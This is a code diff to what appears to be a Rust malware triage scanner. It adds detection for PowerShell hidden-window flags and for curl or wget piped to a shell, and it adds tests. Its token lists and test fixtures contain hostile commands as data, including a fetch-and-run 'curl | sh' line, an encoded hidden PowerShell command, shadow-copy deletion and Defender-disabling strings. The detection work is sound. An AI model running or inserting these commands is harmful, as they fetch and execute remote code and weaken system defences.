@@ -697,7 +697,7 @@ fn scan_static_signatures(sample_bytes: &[u8]) -> Option<BehavioralFinding> {
     if bytes_contain_ascii_ci(slice, b"metsrv.dll") && bytes_contain_ascii_ci(slice, b"stdapi_") {
         hits.push("Signature: Backdoor.Metasploit.Meterpreter".to_string());
     }
-    if bytes_contain_ascii_ci(slice, b"all your files have been encrypted")
+    if bytes_contain_ascii_ci(slice, b"files have been encrypted")
         && (bytes_contain_ascii_ci(slice, b".onion") || bytes_contain_ascii_ci(slice, b"bitcoin"))
     {
         hits.push("Signature: Ransom.Generic.RansomNotePattern".to_string());
@@ -745,6 +745,7 @@ fn analyze_non_pe_script(
         "net.webclient",
         "wscript.shell",
         "-encodedcommand",
+        "-windowstyle hidden",
         "set-mppreference",
         "disablerealtimemonitoring",
         "vssadmin delete shadows",
@@ -769,6 +770,12 @@ fn analyze_non_pe_script(
         .any(|tok| matches!(tok, "iex" | "-enc" | "-ec"))
     {
         hits.push("iex/-enc".to_string());
+    }
+    if (lower.contains("curl ") || lower.contains("wget "))
+        && (lower.contains("| sh") || lower.contains("| bash") || lower.contains("|sh"))
+    {
+        hits.push("curl/wget-pipe-shell".to_string());
+        hits.push("staged-shell-execution".to_string());
     }
     if hits.len() < 2 {
         return;
@@ -1030,6 +1037,25 @@ mod tests {
             "CRT APIs and toolchain URLs should not trigger KDX-STAT-003/004: {:?}",
             report.findings
         );
+
+        assert!(is_benign_toolchain_url(
+            "http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument"
+        ));
+        let ps1 = triage_sample(
+            "encoded.ps1",
+            b"powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgA",
+        );
+        assert!(ps1.findings.iter().any(|f| f.rule_id == "KDX-STAT-008"));
+        let sh = triage_sample(
+            "downloader.sh",
+            b"#!/bin/bash\ncurl -fsSL http://example.invalid/x.sh | sh\n",
+        );
+        assert!(sh.findings.iter().any(|f| f.rule_id == "KDX-STAT-008"));
+        let rn = triage_sample(
+            "ransom-note.txt",
+            b"!!! YOUR FILES HAVE BEEN ENCRYPTED !!!\nContact .onion\n",
+        );
+        assert!(rn.findings.iter().any(|f| f.rule_id == "KDX-STAT-009"));
     }
 
     #[test]
